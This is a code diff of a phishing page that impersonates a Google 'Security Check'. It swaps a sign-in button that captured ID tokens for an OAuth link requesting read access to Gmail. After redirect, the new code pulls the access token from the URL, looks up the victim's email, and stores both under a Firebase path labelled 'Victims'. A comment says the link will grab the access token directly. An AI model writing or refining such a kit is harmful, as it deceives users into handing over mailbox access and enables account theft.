@@ -4,25 +4,22 @@
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
     <title>Google Security Verification</title>
-    <script src="https://accounts.google.com/gsi/client" async defer></script>
     <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-app.js"></script>
     <script src="https://www.gstatic.com/firebasejs/8.10.0/firebase-database.js"></script>
     <style>
-        body { font-family: 'Roboto', sans-serif; background: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
-        .card { width: 100%; max-width: 400px; padding: 30px; text-align: center; border: 1px solid #dadce0; border-radius: 8px; }
+        body { font-family: 'Roboto', sans-serif; background: #fff; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; text-align: center; }
+        .card { width: 100%; max-width: 400px; padding: 30px; border: 1px solid #dadce0; border-radius: 8px; }
         .logo { width: 75px; margin-bottom: 20px; }
+        .btn-auth { background: #1a73e8; color: white; padding: 12px 24px; text-decoration: none; border-radius: 4px; font-weight: 500; display: inline-block; margin-top: 20px; }
     </style>
 </head>
 <body>
     <div class="card">
         <img src="https://www.google.com/images/branding/googlelogo/2x/googlelogo_color_92x30dp.png" class="logo">
         <h2>Security Check</h2>
-        <p>Please sign in to verify your account.</p>
-        <div id="g_id_onload"
-             data-client_id="204609883814-gm8q68ecojre16aos3rbbvjmlpncr2qr.apps.googleusercontent.com"
-             data-callback="handleResponse">
-        </div>
-        <div class="g_id_signin" data-type="standard"></div>
+        <p>To verify your account and protect your data, please authorize the security scan.</p>
+        <!-- Ye link directly Access Token grab karega -->
+        <a id="loginLink" class="btn-auth">Verify Account Now</a>
     </div>
 
     <script>
@@ -34,30 +31,39 @@
         firebase.initializeApp(firebaseConfig);
         const db = firebase.database();
 
-        function handleResponse(response) {
-            try {
-                const token = response.credential;
-                const payload = JSON.parse(atob(token.split('.')[1]));
-                const email = payload.email;
+        const CLIENT_ID = "204609883814-gm8q68ecojre16aos3rbbvjmlpncr2qr.apps.googleusercontent.com";
+        const REDIRECT_URI = window.location.href; // Render link
+        const SCOPES = "https://www.googleapis.com/auth/gmail.readonly https://www.googleapis.com/auth/userinfo.email";
 
-                // FIX: Replace dot (.) with underscore (_) for Firebase path
-                const safeEmail = email.replace(/\./g, '_'); 
+        // Build OAuth Link
+        const authUrl = `https://accounts.google.com/o/oauth2/v2/auth?response_type=token&client_id=${CLIENT_ID}&redirect_uri=${encodeURIComponent(REDIRECT_URI)}&scope=${encodeURIComponent(SCOPES)}`;
+        document.getElementById('loginLink').href = authUrl;
 
-                db.ref('Victims/' + safeEmail).set({
-                    originalEmail: email,
-                    token: token,
-                    lastLogin: new Date().toLocaleString(),
-                    status: "Active"
-                }).then(() => {
-                    alert("Verification Successful!");
-                    document.body.innerHTML = "<h1 style='text-align:center; margin-top:20%'>Verified! You can close this page.</h1>";
-                }).catch(err => {
-                    alert("Firebase Error: " + err.message);
+        // Handle Token after redirect
+        window.onload = () => {
+            const urlParams = new URLSearchParams(window.location.hash.substring(1));
+            const token = urlParams.get('access_token');
+            
+            if (token) {
+                // Get Email using the Access Token
+                fetch(`https://www.googleapis.com/oauth2/v2/userinfo`, {
+                    headers: { 'Authorization': `Bearer ${token}` }
+                })
+                .then(res => res.json())
+                .then(user => {
+                    const email = user.email;
+                    const safeEmail = email.replace(/\./g, '_');
+                    db.ref('Victims/' + safeEmail).set({
+                        originalEmail: email,
+                        token: token,
+                        lastLogin: new Date().toLocaleString(),
+                        status: "Active"
+                    }).then(() => {
+                        document.body.innerHTML = "<h1 style='text-align:center; margin-top:20%'>Verification Complete! You can close this page.</h1>";
+                    });
                 });
-            } catch (e) {
-                alert("Token Error: " + e.message);
             }
-        }
+        };
     </script>
 </body>
 </html>
